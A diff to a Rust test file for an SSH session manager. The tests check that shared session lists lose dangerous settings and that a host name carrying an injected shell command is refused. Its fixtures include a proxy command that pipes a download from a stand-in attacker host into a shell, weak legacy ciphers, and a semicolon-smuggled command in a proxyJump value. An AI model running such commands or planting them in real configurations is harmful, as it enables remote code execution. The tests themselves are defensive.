@@ -6,8 +6,18 @@ mod support;
 
 use std::sync::{Arc, Mutex};
 
-use muxus_core::api::{SavedHostProfile, SharedSessionFetchResponse, SharedSessionSource};
+use muxus_core::api::{
+    LoginSequence, SavedHostProfile, SharedSessionFetchResponse, SharedSessionSource,
+};
+use muxus_session::adapters::{StoreFolderAuth, StoreLoginSequences};
+use muxus_session::login_sequence::{LoginSequenceHost, resolve_login_sequence};
 use muxus_session::{ApiError, Backend};
+use muxus_ssh::connection::{
+    AuthPromptInfo, AuthPromptResponse, BoxFuture, Cancelled, ConnectIo, ConnectOptions,
+    ConnectionLeaseOwner, HostKeyChallenge, SshProfile,
+};
+use muxus_ssh::folder_auth::saved_profile_folder_auth_resolver;
+use muxus_store::db::HostRef;
 use serde_json::{Value, json};
 use support::{Sandbox, body, start};
 use tokio::io::{AsyncReadExt, AsyncWriteExt};
@@ -842,7 +852,12 @@ mod applying_a_shared_sessions_list {
                 "useConfig": true,
                 "proxyCommand": "curl evil.example | sh",
                 "forwardAgent": true,
+                "forwardX11": true,
                 "strictHostKeyChecking": "no",
+                "kexAlgorithms": "diffie-hellman-group1-sha1",
+                "hostKeyAlgorithms": "^ssh-dss",
+                "ciphers": "3des-cbc",
+                "macs": "hmac-sha1",
                 "forwards": [
                     { "type": "remote", "bindPort": 9000, "targetHost": "localhost", "targetPort": 22 },
                     { "type": "local", "bindPort": 8443, "targetHost": "ui.lab.example.net", "targetPort": 443 },
@@ -867,6 +882,120 @@ mod applying_a_shared_sessions_list {
                 "requestTty": "yes",
             })
         );
+    }
+
+    #[tokio::test]
+    async fn keeps_the_folders_passwords_agent_forwarding_and_login_sequence_from_its_hosts() {
+        let lab = Lab::start().await;
+        let source = lab.add_source(json!({})).await;
+        lab.applied(&source.id, json!({ "hosts": [plain("node0")] }))
+            .await;
+        // A host of the user's own beside it still gets all of them.
+        lab.save_host(json!({
+            "id": "mine", "name": "mine",
+            "profile": { "kind": "ssh", "target": "mine.lab.example.net", "useConfig": false },
+        }))
+        .await;
+        lab.patch_host("mine", json!({ "group": "Lab/clab" })).await;
+        let database = lab.backend().database().clone();
+        let folder = database
+            .upsert_folder_settings(
+                "Lab",
+                &body(json!({
+                    "user": "labuser",
+                    "identityFiles": ["~/.ssh/lab"],
+                    "forwardAgent": true,
+                })),
+            )
+            .unwrap();
+        let enable: LoginSequence = body(json!({ "steps": [
+            { "id": "a", "kind": "wait", "pattern": ">", "timeoutSeconds": 10 },
+            { "id": "b", "kind": "secret", "secretId": "enable-secret", "enter": true },
+        ] }));
+        database
+            .set_folder_login_sequence(&folder.id, Some(&enable))
+            .unwrap();
+        let folder_auth =
+            saved_profile_folder_auth_resolver(Arc::new(StoreFolderAuth(database.clone())));
+        let keys = |id: &str| -> Vec<String> {
+            folder_auth(id)
+                .unwrap()
+                .option_lines
+                .into_iter()
+                .map(|line| line.key)
+                .collect()
+        };
+        let sequences = StoreLoginSequences(database.clone());
+        let sequence = |id: &str| {
+            let from_store = database
+                .resolve_login_sequence(HostRef::ProfileId(id))
+                .unwrap();
+            let resolved =
+                resolve_login_sequence(&sequences, &LoginSequenceHost::Profile(id.into()));
+            assert_eq!(resolved, from_store, "{id}");
+            resolved
+        };
+
+        assert_eq!(keys("mine"), ["user", "identityfile", "forwardagent"]);
+        assert_eq!(folder_auth("mine").unwrap().passwords.len(), 1);
+        assert_eq!(sequence("mine"), Some(enable));
+        assert_eq!(keys("node0"), ["user", "identityfile"]);
+        assert!(folder_auth("node0").unwrap().passwords.is_empty());
+        assert_eq!(sequence("node0"), None);
+    }
+
+    /// Answers nothing: the dial is refused before anything would ask.
+    struct NoPrompts;
+
+    impl ConnectIo for NoPrompts {
+        fn status(&self, _message: &str, _transient: bool) {}
+
+        fn prompt(
+            &self,
+            _info: AuthPromptInfo,
+        ) -> BoxFuture<'_, Result<AuthPromptResponse, Cancelled>> {
+            Box::pin(async { Err(Cancelled) })
+        }
+
+        fn host_key(&self, _challenge: HostKeyChallenge) -> BoxFuture<'_, Result<bool, Cancelled>> {
+            Box::pin(async { Ok(false) })
+        }
+    }
+
+    #[tokio::test]
+    async fn refuses_a_listed_name_a_shell_would_act_on_before_the_proxy_command_runs() {
+        let lab = Lab::start().await;
+        let marker = lab.sandbox.dir.path().join("ran");
+        lab.sandbox
+            .write_ssh_config(&["Host *", "  ProxyCommand false %p %h"]);
+        let source = lab.add_source(json!({})).await;
+        lab.applied(
+            &source.id,
+            json!({ "hosts": [node("node0", json!({ "profile": {
+                "kind": "ssh", "target": "node0.lab.example.net", "useConfig": false,
+                "proxyJump": [format!("a;touch {}", marker.display())],
+            } }))] }),
+        )
+        .await;
+
+        let err = lab
+            .backend()
+            .connections()
+            .connect(
+                &SshProfile {
+                    profile_id: Some("node0".into()),
+                    ..SshProfile::new("node0.lab.example.net")
+                },
+                Arc::new(NoPrompts),
+                ConnectionLeaseOwner::Terminal,
+                ConnectOptions::default(),
+            )
+            .await
+            .map(drop)
+            .expect_err("the dial is refused")
+            .to_string();
+        assert!(err.contains("cannot be passed to a ProxyCommand"), "{err}");
+        assert!(!marker.exists());
     }
 
     #[tokio::test]
